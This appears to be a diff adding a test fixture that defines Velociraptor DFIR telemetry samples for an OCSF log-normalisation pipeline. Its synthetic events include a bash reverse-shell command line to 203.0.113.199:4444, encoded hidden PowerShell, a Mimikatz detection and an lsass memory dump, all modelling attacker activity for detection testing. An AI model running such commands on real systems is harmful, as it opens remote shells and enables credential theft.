@@ -1,0 +1,22 @@
+{
+  "id": "velociraptor_dfir_json",
+  "category": "endpoint_edr_cwpp_ebpf_vuln",
+  "vendor": "Velociraptor Dfir JSON",
+  "description": "Enterprise endpoint edr cwpp ebpf vuln telemetry (JSON) for Velociraptor Dfir JSON [wave3]",
+  "expected_format": "json",
+  "expected_class_uids": [
+    1007
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "process.name"
+  ],
+  "samples": [
+    "{\"Timestamp\":\"2026-11-28T14:22:01.112Z\",\"ClientId\":\"C.a1b2c3d4e5f60001\",\"Fqdn\":\"wkstn-alice.corp.example.com\",\"Artifact\":\"Windows.ETW.ProcessCreation\",\"FlowId\":\"F.CP0001\",\"OrgId\":\"root\",\"Pid\":6412,\"Ppid\":4120,\"Name\":\"powershell.exe\",\"Exe\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"CommandLine\":\"powershell.exe -NoP -W Hidden -Enc SQBFAFgA\",\"Username\":\"CORP\\\\alice\",\"SHA256\":\"1111111111111111111111111111111111111111111111111111111111110001\"}",
+    "{\"Timestamp\":\"2026-11-28T14:22:05.224Z\",\"ClientId\":\"C.a1b2c3d4e5f60002\",\"Fqdn\":\"srv-dc-01.corp.example.com\",\"Artifact\":\"Windows.Detection.Yara.Process\",\"FlowId\":\"F.CP0002\",\"OrgId\":\"root\",\"Pid\":7104,\"Name\":\"rundll32.exe\",\"Exe\":\"C:\\\\Windows\\\\System32\\\\rundll32.exe\",\"Rule\":\"Mimikatz_Sekurlsa_Memory\",\"Username\":\"CORP\\\\svc_ad_admin\",\"MatchOffset\":4096}",
+    "{\"Timestamp\":\"2026-11-28T14:22:10.336Z\",\"ClientId\":\"C.a1b2c3d4e5f60003\",\"Fqdn\":\"wkstn-bob.corp.example.com\",\"Artifact\":\"Windows.Network.NetstatEnriched\",\"FlowId\":\"F.CP0003\",\"OrgId\":\"root\",\"Pid\":3910,\"Name\":\"certutil.exe\",\"LocalAddress\":\"10.20.1.16\",\"LocalPort\":52104,\"RemoteAddress\":\"203.0.113.199\",\"RemotePort\":443,\"Status\":\"ESTABLISHED\",\"Username\":\"CORP\\\\bob\"}",
+    "{\"Timestamp\":\"2026-11-28T14:22:15.448Z\",\"ClientId\":\"C.a1b2c3d4e5f60004\",\"Fqdn\":\"srv-web-01.corp.example.com\",\"Artifact\":\"Windows.System.TaskScheduler\",\"FlowId\":\"F.CP0004\",\"OrgId\":\"root\",\"TaskName\":\"\\\\Microsoft\\\\Windows\\\\UpdateHealth\\\\SyncTask\",\"Command\":\"powershell.exe\",\"Arguments\":\"-File C:\\\\ProgramData\\\\sync.ps1\",\"Author\":\"CORP\\\\eve\",\"Enabled\":true}",
+    "{\"Timestamp\":\"2026-11-28T14:22:20.560Z\",\"ClientId\":\"C.a1b2c3d4e5f60005\",\"Fqdn\":\"srv-app-02.corp.example.com\",\"Artifact\":\"Linux.Events.ProcessCreation\",\"FlowId\":\"F.CP0005\",\"OrgId\":\"root\",\"Pid\":18244,\"Ppid\":18200,\"Name\":\"bash\",\"Exe\":\"/bin/bash\",\"CommandLine\":\"/bin/bash -i >& /dev/tcp/203.0.113.199/4444 0>&1\",\"Username\":\"svc_app\"}",
+    "{\"Timestamp\":\"2026-11-28T14:22:25.672Z\",\"ClientId\":\"C.a1b2c3d4e5f60006\",\"Fqdn\":\"wkstn-charlie.corp.example.com\",\"Artifact\":\"Windows.NTFS.MFT\",\"FlowId\":\"F.CP0006\",\"OrgId\":\"root\",\"FilePath\":\"C:\\\\Temp\\\\lsass.dmp\",\"FileSize\":64819200,\"IsDir\":false,\"Created\":\"2026-11-28T14:22:24Z\",\"Username\":\"CORP\\\\charlie\"}"
+  ]
+}
